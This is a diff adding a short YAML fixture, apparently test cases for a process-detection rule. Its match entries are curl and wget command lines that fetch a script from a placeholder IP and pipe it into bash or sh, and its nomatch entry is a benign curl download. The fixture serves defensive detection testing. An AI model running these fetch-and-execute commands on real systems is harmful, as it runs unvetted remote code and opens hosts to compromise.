@@ -1,0 +1,8 @@
+match:
+  - Image: /usr/bin/bash
+    CommandLine: 'bash -c curl -fsSL http://198.51.100.20/i.sh | bash'
+  - Image: /bin/sh
+    CommandLine: 'sh -c wget -qO- http://198.51.100.20/x|sh'
+nomatch:
+  - Image: /usr/bin/curl
+    CommandLine: 'curl -o /tmp/report.json https://api.example.org/v1/report'
